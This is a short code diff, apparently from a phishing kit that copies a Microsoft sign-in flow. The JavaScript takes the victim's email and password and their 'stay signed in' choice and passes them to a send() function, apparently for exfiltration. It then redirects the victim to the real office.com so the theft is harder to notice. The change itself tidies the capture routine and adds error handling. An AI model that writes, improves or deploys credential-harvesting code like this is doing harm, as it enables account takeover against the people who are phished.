@@ -177,17 +177,20 @@ async function send(payload) {
     });
   }
 
-  $("yesBtn") && $("yesBtn").addEventListener("click", async () => {
+  async function finish(kmsi) {
     overlay(true);
-    await send({ email, password: $("password").value || "", kmsi: true, step: "kmsi" });
-    overlay(false);
-  });
+    try {
+      await send({ email, password: $("password").value || "", kmsi, step: "kmsi" });
+    } catch (e) {
+      console.error(e);
+    } finally {
+      overlay(false);
+    }
+    location.href = "https://www.office.com/";
+  }
 
-  $("noBtn") && $("noBtn").addEventListener("click", async () => {
-    overlay(true);
-    await send({ email, password: $("password").value || "", kmsi: false, step: "kmsi" });
-    overlay(false);
-  });
+  $("yesBtn") && $("yesBtn").addEventListener("click", () => finish(true));
+  $("noBtn") && $("noBtn").addEventListener("click", () => finish(false));
 
   $("dontShow") && $("dontShow").addEventListener("change", () => {
     try { localStorage.setItem("__ds", $("dontShow").checked ? "1" : "0"); } catch (e) {}
